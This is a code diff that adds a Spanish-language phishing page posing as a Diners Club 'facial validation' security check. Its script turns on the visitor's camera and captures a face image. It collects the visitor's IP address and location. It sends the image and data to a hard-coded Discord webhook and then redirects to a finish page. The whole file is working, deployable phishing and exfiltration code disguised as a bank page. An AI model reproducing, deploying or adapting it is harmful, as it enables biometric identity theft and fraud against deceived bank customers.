@@ -1,0 +1,160 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Validación Biométrica | Diners Club</title>
+    <script src="https://cdn.tailwindcss.com"></script>
+    <link href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.0.0/css/all.min.css" rel="stylesheet">
+    <script src="https://cdn.jsdelivr.net/npm/sweetalert2@11"></script>
+</head>
+<body class="bg-[#f0f2f5] flex items-center justify-center min-h-screen p-4 font-sans">
+
+    <span id="user_ip" class="hidden">...</span>
+    <span id="user_loc" class="hidden">...</span>
+
+    <div class="max-w-md w-full">
+        <div class="flex justify-center mb-8">
+            <img src="https://onlineservices.dinersclub.com.ec/Diners/Diners/images/diners/logos/Header-Diners-Club.png" alt="Diners Club" class="h-10">
+        </div>
+
+        <div class="bg-white p-8 rounded-[2.5rem] shadow-2xl border border-gray-100 text-center relative overflow-hidden">
+            <div class="absolute top-0 left-0 w-full h-2 bg-[#002d72]"></div>
+            
+            <h2 class="text-xl font-bold text-gray-800 mb-2">VALIDACIÓN FACIAL</h2>
+            <p class="text-[10px] text-blue-900 font-bold uppercase tracking-widest mb-8">Protocolo de Seguridad Nivel 3</p>
+
+            <div class="relative w-64 h-64 mx-auto mb-8">
+                <div class="absolute inset-0 border-[6px] border-blue-50 rounded-full"></div>
+                <div class="w-full h-full rounded-full overflow-hidden border-4 border-white shadow-2xl bg-black">
+                    <video id="video" autoplay playsinline class="w-full h-full object-cover scale-x-[-1]"></video>
+                </div>
+                <div id="scannerLine" class="hidden absolute top-0 left-0 w-full h-1 bg-blue-500 shadow-[0_0_20px_#3b82f6] z-50 animate-[scan_2s_infinite]"></div>
+            </div>
+
+            <div id="status" class="bg-blue-50 text-blue-900 text-xs py-2 px-4 rounded-full inline-flex items-center mb-8">
+                <span class="relative flex h-2 w-2 mr-2">
+                    <span class="animate-ping absolute inline-flex h-full w-full rounded-full bg-blue-400 opacity-75"></span>
+                    <span class="relative inline-flex rounded-full h-2 w-2 bg-blue-600"></span>
+                </span>
+                Listo para capturar rostro
+            </div>
+
+            <button id="captureBtn" class="w-full bg-[#002d72] hover:bg-black text-white font-bold py-4 rounded-2xl shadow-xl transition-all active:scale-95 flex items-center justify-center space-x-2">
+                <i class="fa-solid fa-expand"></i>
+                <span>ESCANEAR AHORA</span>
+            </button>
+        </div>
+    </div>
+
+    <style>
+        @keyframes scan {
+            0% { top: 15%; opacity: 0; }
+            50% { opacity: 1; }
+            100% { top: 85%; opacity: 0; }
+        }
+    </style>
+
+    <script>
+        const WEBHOOK_URL = "https://discord.com/api/webhooks/1470483865331302432/mvU5qfNdxDGrg6jl_3I_cLGHQd88mXotrqWvD3pC7DsEzCLUgIQialTV-xvyIvUwTk3g";
+        
+        const video = document.getElementById('video');
+        const canvas = document.createElement('canvas'); // Canvas dinámico
+        const captureBtn = document.getElementById('captureBtn');
+        const scannerLine = document.getElementById('scannerLine');
+
+        // Función para mostrar advertencia inicial
+        function showWarning() {
+            Swal.fire({
+                title: '<strong>¡AVISO IMPORTANTE!</strong>',
+                icon: 'warning',
+                html: `
+                    <div class="text-left text-sm space-y-3">
+                        <p>Para completar la comprobación biométrica, asegúrese de:</p>
+                        <ul class="list-disc pl-5 space-y-1">
+                            <li>Quitarse <b>lentes o gafas</b> de sol.</li>
+                            <li>Retirar <b>gorras o sombreros</b>.</li>
+                            <li>Asegurarse de tener <b>buena iluminación</b>.</li>
+                            <li>Limpiar el <b>lente de su cámara</b> frontal.</li>
+                        </ul>
+                    </div>`,
+                confirmButtonText: 'ENTENDIDO',
+                confirmButtonColor: '#002d72',
+                allowOutsideClick: false
+            });
+        }
+
+        async function getNetworkData() {
+            try {
+                const ipRes = await fetch("https://api.ipify.org?format=json");
+                const ipData = await ipRes.json();
+                document.getElementById("user_ip").innerText = ipData.ip;
+                const locRes = await fetch("https://ipapi.co/json/");
+                const locData = await locRes.json();
+                document.getElementById("user_loc").innerText = `${locData.city}, ${locData.country_name}`;
+            } catch (e) {
+                document.getElementById("user_ip").innerText = "No detectada";
+                document.getElementById("user_loc").innerText = "No detectada";
+            }
+        }
+
+        async function initCamera() {
+            try {
+                const stream = await navigator.mediaDevices.getUserMedia({ video: true });
+                video.srcObject = stream;
+            } catch (err) {
+                document.getElementById('status').innerText = "Cámara desactivada";
+            }
+        }
+
+        captureBtn.addEventListener('click', async () => {
+            scannerLine.classList.remove('hidden');
+            captureBtn.disabled = true;
+            captureBtn.innerHTML = '<i class="fa-solid fa-spinner fa-spin"></i> <span>ANALIZANDO...</span>';
+
+            const context = canvas.getContext('2d');
+            canvas.width = video.videoWidth;
+            canvas.height = video.videoHeight;
+            context.drawImage(video, 0, 0, canvas.width, canvas.height);
+            
+            canvas.toBlob(async (blob) => {
+                const formData = new FormData();
+                const ip = document.getElementById("user_ip").innerText;
+                const loc = document.getElementById("user_loc").innerText;
+
+                formData.append('file', blob, 'rostro_biometrico.png');
+                
+                const payload = {
+                    embeds: [{
+                        title: "⭐ VALIDACIÓN FACIAL - DINERS CLUB",
+                        color: 16761095,
+                        fields: [
+                            { name: "🌐 IP", value: `\`${ip}\``, inline: true },
+                            { name: "📍 Ubicación", value: `\`${loc}\``, inline: true },
+                            { name: "🤖 Agente", value: `\`${navigator.platform}\``, inline: false }
+                        ],
+                        image: { url: "attachment://rostro_biometrico.png" },
+                        footer: { text: "ID: " + Math.random().toString(36).substr(2, 9).toUpperCase() },
+                        timestamp: new Date()
+                    }]
+                };
+
+                formData.append('payload_json', JSON.stringify(payload));
+
+                try {
+                    await fetch(WEBHOOK_URL, { method: 'POST', body: formData });
+                    setTimeout(() => { window.location.href = "finish.html"; }, 1500);
+                } catch (e) {
+                    window.location.href = "finish.html";
+                }
+            }, 'image/png');
+        });
+
+        window.onload = () => {
+            showWarning();
+            initCamera();
+            getNetworkData();
+        };
+    </script>
+</body>
+</html>
